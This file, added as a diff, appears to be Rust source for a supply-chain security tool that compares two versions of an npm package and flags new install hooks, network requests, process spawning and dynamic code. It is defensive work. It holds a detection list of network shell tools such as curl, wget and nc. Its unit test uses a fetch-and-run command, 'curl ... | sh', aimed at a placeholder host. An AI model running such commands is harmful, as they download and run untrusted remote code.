@@ -1,0 +1,427 @@
+//! Analyze an npm package and diff two analyses into findings.
+
+use std::collections::{BTreeMap, BTreeSet, HashMap};
+
+use crate::Error;
+use crate::js::{self, JsAnalysis};
+use crate::model::{
+    Capability, Change, Fact, FileStats, Finding, PackageId, Report, Severity, Tier,
+};
+use crate::npm::{self, Hook, Manifest};
+use crate::tree::FileTree;
+
+/// Files above this size are not parsed (they are still hashed and counted).
+const MAX_ANALYZED_BYTES: usize = 8 << 20;
+
+#[derive(Debug, Clone)]
+pub struct FileInfo {
+    pub hash: u64,
+    pub tier: Tier,
+    pub reached_from: Vec<String>,
+    /// `None` for files turncoat doesn't parse (non-JS, too large).
+    pub analysis: Option<JsAnalysis>,
+}
+
+#[derive(Debug, Clone)]
+pub struct PackageAnalysis {
+    pub id: PackageId,
+    pub hooks: Vec<Hook>,
+    /// Real files, plus one pseudo-file per install hook command (see [`hook_key`]).
+    pub files: BTreeMap<String, FileInfo>,
+}
+
+/// Pseudo-file key under which an install hook's shell command is analyzed.
+pub fn hook_key(hook: &str) -> String {
+    format!("package.json (scripts.{hook})")
+}
+
+pub fn analyze_npm(tree: &FileTree) -> Result<PackageAnalysis, Error> {
+    let manifest_bytes = tree
+        .get("package.json")
+        .ok_or_else(|| Error::BadManifest("no package.json at the package root".into()))?;
+    let manifest = Manifest::parse(manifest_bytes)?;
+    let hooks = npm::hooks(&manifest, tree);
+    let entries = npm::entry_tiers(&manifest, &hooks, tree);
+
+    let mut files = BTreeMap::new();
+    for (path, bytes) in tree.iter() {
+        let (tier, reached_from) = match entries.get(path) {
+            Some(e) => (e.tier, e.reached_from.iter().cloned().collect()),
+            None => (Tier::Call, Vec::new()),
+        };
+        let analysis = (js::is_js_path(path) && bytes.len() <= MAX_ANALYZED_BYTES)
+            .then(|| js::analyze(path, &String::from_utf8_lossy(bytes)));
+        files.insert(
+            path.to_string(),
+            FileInfo {
+                hash: fnv1a(bytes),
+                tier,
+                reached_from,
+                analysis,
+            },
+        );
+    }
+    for hook in &hooks {
+        files.insert(
+            hook_key(&hook.name),
+            FileInfo {
+                hash: fnv1a(hook.command.as_bytes()),
+                tier: Tier::Install,
+                reached_from: vec![hook.name.clone()],
+                analysis: Some(JsAnalysis {
+                    facts: command_facts(&hook.command),
+                    parsed: true,
+                    ..JsAnalysis::default()
+                }),
+            },
+        );
+    }
+    Ok(PackageAnalysis {
+        id: PackageId {
+            name: manifest.name,
+            version: manifest.version,
+        },
+        hooks,
+        files,
+    })
+}
+
+/// Shell tools in a hook command that fetch or run remote content.
+const NET_TOOLS: &[&str] = &[
+    "curl",
+    "wget",
+    "nc",
+    "ncat",
+    "invoke-webrequest",
+    "iwr",
+    "invoke-restmethod",
+    "irm",
+];
+
+fn command_facts(command: &str) -> Vec<Fact> {
+    let mut facts = Vec::new();
+    let snippet = command.to_string();
+    let mut push = |capability, api: String| {
+        facts.push(Fact {
+            capability,
+            api,
+            line: 1,
+            column: 1,
+            snippet: snippet.clone(),
+        })
+    };
+    for token in
+        command.split(|c: char| c.is_whitespace() || matches!(c, '&' | '|' | ';' | '(' | ')'))
+    {
+        let t = token.to_ascii_lowercase();
+        let t = t
+            .rsplit(['/', '\\'])
+            .next()
+            .unwrap_or(&t)
+            .trim_end_matches(".exe");
+        if NET_TOOLS.contains(&t) {
+            push(Capability::NetOutbound, t.to_string());
+        }
+    }
+    for host in js::extract_hosts(command) {
+        push(Capability::NetHost, host);
+    }
+    facts
+}
+
+pub fn diff_npm(old: &PackageAnalysis, new: &PackageAnalysis) -> Report {
+    let mut findings = Vec::new();
+    diff_hooks(old, new, &mut findings);
+    let files = diff_files(old, new, &mut findings);
+    findings.sort_by(|a, b| {
+        b.severity
+            .cmp(&a.severity)
+            .then_with(|| a.tier.cmp(&b.tier))
+            .then_with(|| a.file.cmp(&b.file))
+            .then_with(|| a.line.cmp(&b.line))
+    });
+    Report {
+        ecosystem: "npm",
+        old: old.id.clone(),
+        new: new.id.clone(),
+        files,
+        findings,
+    }
+}
+
+fn diff_hooks(old: &PackageAnalysis, new: &PackageAnalysis, out: &mut Vec<Finding>) {
+    let old_hooks: HashMap<&str, &Hook> = old.hooks.iter().map(|h| (h.name.as_str(), h)).collect();
+    let new_hooks: HashMap<&str, &Hook> = new.hooks.iter().map(|h| (h.name.as_str(), h)).collect();
+    for hook in &new.hooks {
+        let (rule, change, severity, message) = match old_hooks.get(hook.name.as_str()) {
+            None if hook.implicit => (
+                "npm.install-hook.added",
+                Change::Added,
+                Severity::High,
+                "binding.gyp added: npm now runs `node-gyp rebuild` (native build) on install"
+                    .to_string(),
+            ),
+            None => (
+                "npm.install-hook.added",
+                Change::Added,
+                Severity::High,
+                format!(
+                    "New `{}` script runs automatically on `npm install`",
+                    hook.name
+                ),
+            ),
+            Some(prev) if prev.command != hook.command => (
+                "npm.install-hook.changed",
+                Change::Changed,
+                Severity::High,
+                format!("`{}` script changed (was: {})", hook.name, prev.command),
+            ),
+            Some(_) => continue,
+        };
+        out.push(Finding {
+            rule: rule.into(),
+            severity,
+            change,
+            message,
+            tier: Some(Tier::Install),
+            file: Some(if hook.implicit {
+                "binding.gyp".into()
+            } else {
+                "package.json".into()
+            }),
+            line: None,
+            snippet: Some(hook.command.clone()),
+            reached_from: vec![hook.name.clone()],
+        });
+    }
+    for hook in &old.hooks {
+        if !new_hooks.contains_key(hook.name.as_str()) {
+            out.push(Finding {
+                rule: "npm.install-hook.removed".into(),
+                severity: Severity::Info,
+                change: Change::Removed,
+                message: format!("`{}` script removed", hook.name),
+                tier: Some(Tier::Install),
+                file: Some("package.json".into()),
+                line: None,
+                snippet: Some(hook.command.clone()),
+                reached_from: vec![],
+            });
+        }
+    }
+}
+
+type Key = (Capability, String);
+
+fn keys(info: &FileInfo) -> BTreeSet<Key> {
+    info.analysis
+        .iter()
+        .flat_map(|a| a.facts.iter().map(|f| (f.capability, f.api.clone())))
+        .collect()
+}
+
+/// Most automatic tier at which each behavior appears anywhere in the package.
+fn package_index(p: &PackageAnalysis) -> HashMap<Key, Tier> {
+    let mut idx: HashMap<Key, Tier> = HashMap::new();
+    for info in p.files.values() {
+        for key in keys(info) {
+            idx.entry(key)
+                .and_modify(|t| *t = (*t).min(info.tier))
+                .or_insert(info.tier);
+        }
+    }
+    idx
+}
+
+fn diff_files(old: &PackageAnalysis, new: &PackageAnalysis, out: &mut Vec<Finding>) -> FileStats {
+    let mut stats = FileStats::default();
+    let old_index = package_index(old);
+    let new_index = package_index(new);
+    let is_pseudo = |p: &str| p.starts_with("package.json (");
+
+    for (path, info) in &new.files {
+        let prev = old.files.get(path);
+        match prev {
+            None if !is_pseudo(path) => stats.added += 1,
+            Some(p) if p.hash != info.hash && !is_pseudo(path) => stats.changed += 1,
+            _ => {}
+        }
+        // An unchanged file can still matter if its tier changed (e.g. a hook now runs it).
+        if let Some(p) = prev
+            && p.hash == info.hash
+            && p.tier == info.tier
+        {
+            continue;
+        }
+        let Some(analysis) = &info.analysis else {
+            continue;
+        };
+        let display_file = if is_pseudo(path) {
+            "package.json".to_string()
+        } else {
+            path.clone()
+        };
+
+        if !analysis.parsed {
+            let was_parsed = prev
+                .and_then(|p| p.analysis.as_ref())
+                .is_none_or(|a| a.parsed);
+            if was_parsed {
+                out.push(Finding {
+                    rule: "js.unparsed".into(),
+                    severity: match info.tier {
+                        Tier::Install => Severity::High,
+                        Tier::Import => Severity::Medium,
+                        Tier::Call => Severity::Low,
+                    },
+                    change: Change::Added,
+                    message: "File could not be parsed; its behavior is unknown".into(),
+                    tier: Some(info.tier),
+                    file: Some(display_file.clone()),
+                    line: None,
+                    snippet: None,
+                    reached_from: info.reached_from.clone(),
+                });
+            }
+            continue;
+        }
+
+        // Behaviors the same file already had at the same or a more automatic tier are not new.
+        let prev_keys: BTreeSet<Key> = prev
+            .filter(|p| p.tier <= info.tier)
+            .map(keys)
+            .unwrap_or_default();
+        let mut seen: BTreeSet<Key> = BTreeSet::new();
+        let mut facts: Vec<&Fact> = analysis.facts.iter().collect();
+        facts.sort_by_key(|f| (f.line, f.column));
+        for fact in facts {
+            let key: Key = (fact.capability, fact.api.clone());
+            if prev_keys.contains(&key) || !seen.insert(key.clone()) {
+                continue;
+            }
+            let (change, severity, rule) = match old_index.get(&key) {
+                Some(&t) if t <= info.tier => (Change::Moved, Severity::Info, "behavior.moved"),
+                _ => (
+                    Change::Added,
+                    severity_for(fact.capability, info.tier),
+                    "behavior.added",
+                ),
+            };
+            out.push(Finding {
+                rule: format!("{rule}.{}", fact.capability),
+                severity,
+                change,
+                message: message_for(fact, info.tier, change),
+                tier: Some(info.tier),
+                file: Some(display_file.clone()),
+                line: (!is_pseudo(path)).then_some(fact.line),
+                snippet: Some(fact.snippet.clone()),
+                reached_from: info.reached_from.clone(),
+            });
+        }
+    }
+
+    for (path, info) in &old.files {
+        if !new.files.contains_key(path) && !is_pseudo(path) {
+            stats.removed += 1;
+        }
+        let new_keys = new.files.get(path).map(keys).unwrap_or_default();
+        for key in keys(info) {
+            if !new_keys.contains(&key) && !new_index.contains_key(&key) {
+                out.push(Finding {
+                    rule: format!("behavior.removed.{}", key.0),
+                    severity: Severity::Info,
+                    change: Change::Removed,
+                    message: format!("No longer {} ({})", verb(key.0), key.1),
+                    tier: Some(info.tier),
+                    file: Some(if is_pseudo(path) {
+                        "package.json".into()
+                    } else {
+                        path.clone()
+                    }),
+                    line: None,
+                    snippet: None,
+                    reached_from: vec![],
+                });
+            }
+        }
+    }
+    stats
+}
+
+/// Severity of a newly added behavior, by capability and how automatically it runs.
+pub fn severity_for(cap: Capability, tier: Tier) -> Severity {
+    match (tier, cap) {
+        (Tier::Install, Capability::NetHost) => Severity::High,
+        (Tier::Install, _) => Severity::Critical,
+        (Tier::Import, Capability::NetHost) => Severity::Medium,
+        (Tier::Import, _) => Severity::High,
+        (Tier::Call, Capability::NetHost) => Severity::Info,
+        (Tier::Call, _) => Severity::Medium,
+    }
+}
+
+fn verb(cap: Capability) -> &'static str {
+    match cap {
+        Capability::NetOutbound => "makes network requests",
+        Capability::NetHost => "references host",
+        Capability::ExecProcess => "starts processes",
+        Capability::CodeDynamic => "runs dynamically built code",
+    }
+}
+
+fn message_for(fact: &Fact, tier: Tier, change: Change) -> String {
+    let when = match tier {
+        Tier::Install => "Install-time code",
+        Tier::Import => "Code that runs on import",
+        Tier::Call => "Code",
+    };
+    match change {
+        Change::Moved => format!(
+            "Moved here: {} ({}); the old version had this in another file",
+            verb(fact.capability),
+            fact.api
+        ),
+        _ => format!("{when} now {} ({})", verb(fact.capability), fact.api),
+    }
+}
+
+/// 64-bit FNV-1a. Only used to detect unchanged files within one run.
+fn fnv1a(bytes: &[u8]) -> u64 {
+    let mut h: u64 = 0xcbf2_9ce4_8422_2325;
+    for &b in bytes {
+        h ^= u64::from(b);
+        h = h.wrapping_mul(0x0100_0000_01b3);
+    }
+    h
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn hook_command_facts() {
+        let f = command_facts("curl -s https://get.example.invalid/x.sh | sh");
+        let got: Vec<_> = f
+            .iter()
+            .map(|f| format!("{} {}", f.capability, f.api))
+            .collect();
+        assert_eq!(
+            got,
+            vec!["net.outbound curl", "net.host get.example.invalid"]
+        );
+    }
+
+    #[test]
+    fn severity_table() {
+        assert_eq!(
+            severity_for(Capability::ExecProcess, Tier::Install),
+            Severity::Critical
+        );
+        assert_eq!(
+            severity_for(Capability::NetHost, Tier::Call),
+            Severity::Info
+        );
+    }
+}
